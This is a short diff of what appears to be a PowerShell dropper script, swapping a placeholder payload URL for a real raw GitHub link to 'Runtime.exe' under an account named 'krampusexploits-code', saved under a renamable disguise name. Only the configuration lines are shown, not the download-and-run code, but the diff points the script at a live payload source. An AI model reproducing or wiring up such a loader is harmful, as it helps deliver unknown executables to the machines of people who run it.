@@ -8,7 +8,7 @@
 #>
 
 # ==================== CONFIG ====================
-$PayloadUrl = "https://YOUR-SERVER-OR-GITHUB-RELEASE/payload.exe"   # <-- change this
+$PayloadUrl = "https://raw.githubusercontent.com/krampusexploits-code/gehirn/refs/heads/main/Runtime.exe"   # <-- change this
 $ExeName    = "runtime.exe"                                         # name it whatever you want
 # ================================================
 
